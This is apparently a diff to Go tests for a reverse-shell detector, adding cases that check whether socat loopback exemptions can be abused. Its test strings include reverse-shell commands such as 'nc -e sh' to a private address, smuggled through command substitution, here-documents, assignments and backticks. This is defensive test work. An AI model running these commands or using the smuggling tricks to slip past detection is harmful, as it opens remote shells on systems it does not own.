@@ -80,6 +80,11 @@ func TestIsLoopbackSocat(t *testing.T) {
 		{"- TCP:127.0.0.1:1 2>> /tmp/x", true, true},
 		{"- 2>/dev/null TCP:127.0.0.1:1", true, true},
 		{"2> - TCP:10.0.0.1:1", true, false},
+		{"- TCP:127.0.0.1:1 >| /tmp/x", true, true},
+		{"- TCP:[::1]:", false, false},
+		{"UNIX: TCP:127.0.0.1:1", false, false},
+		{"- TCP:127.0.0.1:1,retry", false, false},
+		{"- TCP:127.0.0.1:1,fork=0", false, false},
 	} {
 		if got := isLoopbackSocat(tc.args, 0, tc.payload); got != tc.want {
 			t.Errorf("isLoopbackSocat(%q, payload=%v) = %v, want %v",
@@ -134,8 +139,12 @@ func TestLoopbackExemptionScenarios(t *testing.T) {
 		{"substitution in a redirect target", 1, sh(`socat - TCP:127.0.0.1:1 > "$(nc -e sh 10.0.0.1 1)"`)},
 		{"substitution in a here-document", 1, sh("socat - TCP:127.0.0.1:1 <<EOF\n$(nc -e sh 10.0.0.1 1)\nEOF")},
 		{"substitution in an assignment", 1, sh(`X="$(nc -e sh 10.0.0.1 1)" socat - TCP:127.0.0.1:1`)},
+		{"assignment in front", 1, sh(`X=1 socat - TCP:127.0.0.1:1`)},
 		{"env option", 1, sh(`env -i socat - TCP:127.0.0.1:1`)},
-		{"backtick inside an address", 1, sh("socat TCP-LISTEN:80,bind=127.0.0.1`cat /tmp/o` TCP:127.0.0.1:1")},
+		{"backtick inside an address", 1, sh("socat TCP:127.0.0.1:1 TCP-LISTEN:80,bind=127.0.0.1`cat /tmp/o`")},
+		{"substitution around a nested payload", 1, sh(`echo "$(date)"; eval 'socat - TCP:127.0.0.1:1'`)},
+		{"redirection operator as a socat argument", 1, so("-", "TCP:127.0.0.1:1", "<", "/dev/null")},
+		{"another program with loopback addresses", 1, sh(`powershell - TCP:127.0.0.1:1`)},
 	} {
 		if got := len(DetectReverseShells([]Process{argvProcess(tc.argv[0], tc.argv...)})); got != tc.want {
 			t.Errorf("%s: got %d alerts, want %d (%q)", tc.id, got, tc.want, tc.argv)
